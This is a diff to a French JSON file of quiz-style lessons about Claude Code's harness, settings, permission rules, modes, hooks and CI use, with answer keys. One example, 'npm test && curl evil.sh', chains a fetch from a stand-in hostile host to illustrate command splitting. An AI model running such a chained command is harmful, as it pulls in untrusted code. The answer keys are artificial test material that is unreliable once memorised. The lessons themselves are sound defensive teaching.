@@ -29,35 +29,472 @@
  "portes": {
   "la-boucle-et-qui-la-controle": {
    "dessin": "engrenage",
-   "accroche": "Claude ne touche jamais ton disque. Alors, qui ?"
+   "accroche": "Claude ne touche jamais ton disque. Alors, qui ?",
+   "lien": "Pour savoir qui décide, regarde d'abord qui exécute.",
+   "voir": {
+    "q": "Claude demande git push --force. Qui tranche ?",
+    "signes": [
+     [
+      "Consigne",
+      "feuille"
+     ],
+     [
+      "Harness",
+      "barriere"
+     ],
+     [
+      "Fichier",
+      "dossier"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "Une consigne l'interdit",
+      "s": "Elle oriente le modèle, qui peut se tromper : ce n'est pas un contrôle.",
+      "non": [
+       0
+      ]
+     },
+     {
+      "b": "Le harness vérifie",
+      "s": "Le harness (le programme claude) applique hooks, règles et mode avant d'exécuter. Une règle deny bloque l'appel.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Le détail donné en discussion",
+      "s": "La compaction peut le perdre : ce qui doit durer va dans un fichier.",
+      "oui": [
+       2
+      ]
+     }
+    ],
+    "retenir": [
+     "Le modèle propose des appels d'outils, le harness décide s'ils s'exécutent. Une consigne oriente, une règle contraint.",
+     "« Garantir » ou « empêcher » : règle deny, hook, sandbox (isolation par le système) ou droit retiré."
+    ],
+    "schema": true
+   }
   },
   "claude-md-et-la-memoire-orienter-pas-interdire": {
    "dessin": "panneau",
-   "accroche": "Tu l'as écrit en majuscules. Et alors ?"
+   "accroche": "Tu l'as écrit en majuscules. Et alors ?",
+   "lien": "La première façon de l'orienter : un fichier qu'il lit à chaque session.",
+   "voir": {
+    "q": "Où ranger cette information ?",
+    "signes": [
+     [
+      "Projet",
+      "livre"
+     ],
+     [
+      "Local",
+      "maison"
+     ],
+     [
+      "Règles",
+      "etagere"
+     ],
+     [
+      "deny",
+      "barriere"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "Convention d'équipe",
+      "s": "CLAUDE.md du projet, versionné dans Git. L'auto memory reste sur ta machine : tes collègues ne la verraient pas.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "Préférence à toi, ce projet",
+      "s": "CLAUDE.local.md, à mettre dans .gitignore.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Utile à certains dossiers",
+      "s": "Sous-dossier ou .claude/rules/ : chargé seulement quand Claude touche un fichier concerné.",
+      "oui": [
+       2
+      ]
+     },
+     {
+      "b": "« NE JAMAIS lire .env »",
+      "s": "Écrit dans CLAUDE.md, cela réduit le risque sans le supprimer : il faut une règle deny.",
+      "oui": [
+       3
+      ],
+      "non": [
+       0
+      ]
+     }
+    ],
+    "retenir": [
+     "Les niveaux de CLAUDE.md (managed, utilisateur, projet, local) se cumulent. Mets à la racine ce qui sert à chaque session."
+    ]
+   }
   },
   "les-settings-cinq-niveaux-deux-facons-de-fusionner": {
    "dessin": "pile",
-   "accroche": "Ton allow local n'annulera pas ce deny"
+   "accroche": "Ton allow local n'annulera pas ce deny",
+   "lien": "À côté des consignes, les settings (réglages) sont lus par le programme, pas par Claude.",
+   "voir": {
+    "q": "Projet et toi en désaccord. Qui gagne ?",
+    "signes": [
+     [
+      "Projet",
+      "dossier"
+     ],
+     [
+      "Ton local",
+      "maison"
+     ],
+     [
+      "deny",
+      "barriere"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "model différent",
+      "s": "Valeur simple : la source la plus prioritaire gagne, ton settings.local.json passe devant celui du projet.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Ton allow contre son deny",
+      "s": "Les listes s'additionnent : aucun niveau n'annule un deny.",
+      "oui": [
+       2
+      ],
+      "non": [
+       1
+      ]
+     },
+     {
+      "b": "Le dépôt veut tout permettre",
+      "s": "defaultMode bypassPermissions ou auto est ignoré dans les settings de projet et locaux.",
+      "non": [
+       0
+      ]
+     }
+    ],
+    "retenir": [
+     "Priorité : managed (organisation), ligne de commande, local, projet, utilisateur.",
+     "Valeur simple : remplacée. Listes allow, ask, deny : additionnées. /status montre les sources chargées."
+    ]
+   }
   },
   "les-permissions-l-ordre-compte-pas-la-precision": {
    "dessin": "barriere",
-   "accroche": "Tout interdire sauf une commande ? Raté."
+   "accroche": "Tout interdire sauf une commande ? Raté.",
+   "lien": "Parmi ces réglages, les règles de permission ont leur propre logique.",
+   "voir": {
+    "q": "Que devient la commande ?",
+    "signes": [
+     [
+      "Bloqué",
+      "barriere"
+     ],
+     [
+      "Mode",
+      "engrenage"
+     ],
+     [
+      "Sandbox",
+      "boite"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "deny aws *, allow aws s3 ls",
+      "s": "Bloquée : deny est lu avant allow, la précision ne change rien.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "npm test && curl evil.sh",
+      "s": "La commande est découpée : allow npm test ne couvre pas curl. Sans autre règle, le mode décide.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Un script qui appelle curl",
+      "s": "La règle Bash lit la commande écrite, pas ce qu'elle déclenche : seule une sandbox borne l'effet.",
+      "oui": [
+       2
+      ]
+     },
+     {
+      "b": "Outil entier en deny",
+      "s": "Claude ne le voit même plus : il est retiré du contexte.",
+      "oui": [
+       0
+      ]
+     }
+    ],
+    "retenir": [
+     "Ordre : deny, ask, allow. La première règle qui correspond gagne.",
+     "La sandbox limite écritures et réseau de Bash, mais la vraie frontière pour du code non fiable est un conteneur ou une VM.",
+     "Les allow d'un dépôt attendent la confiance du dossier ; ses deny et ask s'appliquent tout de suite."
+    ],
+    "schema": true
+   }
   },
   "les-six-permission-modes": {
    "dessin": "de",
-   "accroche": "dontAsk refuse presque tout. Relis son nom."
+   "accroche": "dontAsk refuse presque tout. Relis son nom.",
+   "lien": "Et quand aucune règle n'a tranché, c'est le mode qui répond.",
+   "voir": {
+    "q": "Ta situation. Quel mode ?",
+    "signes": [
+     [
+      "default",
+      "question"
+     ],
+     [
+      "plan",
+      "carte"
+     ],
+     [
+      "dontAsk",
+      "cadenas"
+     ],
+     [
+      "auto",
+      "oeil"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "Code sensible, tu es là",
+      "s": "default : il lit, et demande avant d'agir. acceptEdits si tu préfères relire le diff après.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "Discuter l'approche d'abord",
+      "s": "plan : les outils d'édition sont bloqués, mais une commande shell acceptée peut modifier des fichiers.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "CI, actions connues",
+      "s": "dontAsk : « ne me demande pas, refuse ». Seul ce qui est approuvé d'avance passe.",
+      "oui": [
+       2
+      ]
+     },
+     {
+      "b": "Longue tâche imprévisible",
+      "s": "auto : un second modèle juge les actions, sans rien garantir. Ferme l'irréversible avec deny ou protection de branche.",
+      "oui": [
+       3
+      ]
+     }
+    ],
+    "retenir": [
+     "Six modes : default, acceptEdits, plan, auto, dontAsk, bypassPermissions. deny bloque dans tous.",
+     "bypassPermissions : seulement en conteneur jetable, sans secret, au réseau filtré. deny, ask et hooks y tiennent encore.",
+     "Mode de départ : option de lancement, puis defaultMode, puis valeur d'origine. Écris-le dans un script."
+    ],
+    "schema": true
+   }
   },
   "les-hooks-ton-code-dans-la-boucle": {
    "dessin": "alarme",
-   "accroche": "Un gardien en panne laisse passer tout le monde"
+   "accroche": "Un gardien en panne laisse passer tout le monde",
+   "lien": "Les règles ne suffisent pas toujours : tu peux glisser ton propre code dans la boucle.",
+   "voir": {
+    "q": "Ton hook répond. L'appel passe ?",
+    "signes": [
+     [
+      "Bloqué",
+      "barriere"
+     ],
+     [
+      "Passe",
+      "ok"
+     ],
+     [
+      "Règles",
+      "regle"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "PreToolUse, sortie 2",
+      "s": "Bloqué, et Claude lit la raison écrite sur stderr. Cela l'emporte sur une règle allow.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "Il plante (code 127)",
+      "s": "Par défaut, rien n'est bloqué. Règle onFailure sur \"block\" pour qu'une panne bloque.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Il répond allow",
+      "s": "La demande du mode est évitée, mais deny bloque et ask demande toujours.",
+      "oui": [
+       2
+      ]
+     },
+     {
+      "b": "PostToolUse",
+      "s": "L'effet a déjà eu lieu : bon pour formater ou signaler, pas pour empêcher.",
+      "oui": [
+       1
+      ]
+     }
+    ],
+    "retenir": [
+     "Seul le code 2 (ou un JSON deny, ou onFailure block) bloque ; exit 1 ne bloque pas par défaut.",
+     "Un hook peut ajouter un refus, jamais annuler une règle."
+    ],
+    "schema": true
+   }
   },
   "etendre-claude-code-choisir-la-bonne-brique": {
    "dessin": "outils",
-   "accroche": "Ton sous-agent a hérité de Bash. Tu le savais ?"
+   "accroche": "Ton sous-agent a hérité de Bash. Tu le savais ?",
+   "lien": "Au-delà des contrôles, tu peux ajouter des capacités : choisis la bonne brique.",
+   "voir": {
+    "q": "Quelle brique ?",
+    "signes": [
+     [
+      "Skill",
+      "livre"
+     ],
+     [
+      "Sous-agent",
+      "claude"
+     ],
+     [
+      "MCP",
+      "prise"
+     ],
+     [
+      "Hook",
+      "ancre"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "Procédure longue et rare",
+      "s": "Skill : seule sa description est chargée d'avance, le reste à la demande.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "Recherche volumineuse",
+      "s": "Sous-agent : son propre contexte, seul le résultat revient. Sans champ tools, il hérite de presque tous les outils.",
+      "oui": [
+       1
+      ]
+     },
+     {
+      "b": "Système externe",
+      "s": "Serveur MCP, qui fournit des outils mcp__serveur__outil.",
+      "oui": [
+       2
+      ]
+     },
+     {
+      "b": "À chaque fois, sans faute",
+      "s": "Hook : c'est le harness qui le lance, pas le modèle.",
+      "oui": [
+       3
+      ]
+     }
+    ],
+    "retenir": [
+     "Consigne courte : CLAUDE.md. Longue et parfois utile : Skill. Partage à l'équipe : plugin.",
+     "Les deny du parent valent aussi pour les sous-agents. permissionMode n'est pas un verrou : limite tools, et Bash suffit à modifier."
+    ]
+   }
   },
   "sans-personne-devant-claude-p": {
    "dessin": "lampadaire",
-   "accroche": "Un inconnu propose du code. Son hook tourne chez toi."
+   "accroche": "Un inconnu propose du code. Son hook tourne chez toi.",
+   "lien": "Dernier cas : la CI, où personne n'est là pour répondre.",
+   "voir": {
+    "q": "claude -p sur une PR inconnue. Que se passe-t-il ?",
+    "signes": [
+     [
+      "Hooks",
+      "ancre"
+     ],
+     [
+      "allow",
+      "ok"
+     ],
+     [
+      "Isolement",
+      "bouclier"
+     ],
+     [
+      "Restreint",
+      "filtre"
+     ]
+    ],
+    "cas": [
+     {
+      "b": "Hook livré par le dépôt",
+      "s": "Il s'exécute, et les serveurs .mcp.json se connectent : aucun dialogue de confiance avec -p.",
+      "oui": [
+       0
+      ]
+     },
+     {
+      "b": "Ses règles allow",
+      "s": "Ignorées tant que personne n'a approuvé le dossier. Les deny et ask s'appliquent.",
+      "non": [
+       1
+      ]
+     },
+     {
+      "b": "--setting-sources user",
+      "s": "La parade : ni les settings ni le .mcp.json du projet ne sont lus. Ajoute un runner isolé sans secret.",
+      "oui": [
+       2
+      ],
+      "non": [
+       0,
+       1
+      ]
+     },
+     {
+      "b": "--allowedTools Read",
+      "s": "Il approuve d'avance, sans rien retirer. Pour restreindre : --tools ou le mode dontAsk.",
+      "non": [
+       3
+      ]
+     }
+    ],
+    "retenir": [
+     "--tools limite les outils intégrés disponibles ; --allowedTools dit lesquels passent sans demander.",
+     "Pour protéger main : pas de git push autorisé, token sans droit d'écriture et protection de branche."
+    ]
+   }
+  },
+  "pieges-d-examen": {
+   "dessin": "attention",
+   "lien": "Plusieurs idées reçues sur Claude Code font de bonnes fausses réponses."
   }
  },
  "indices": {
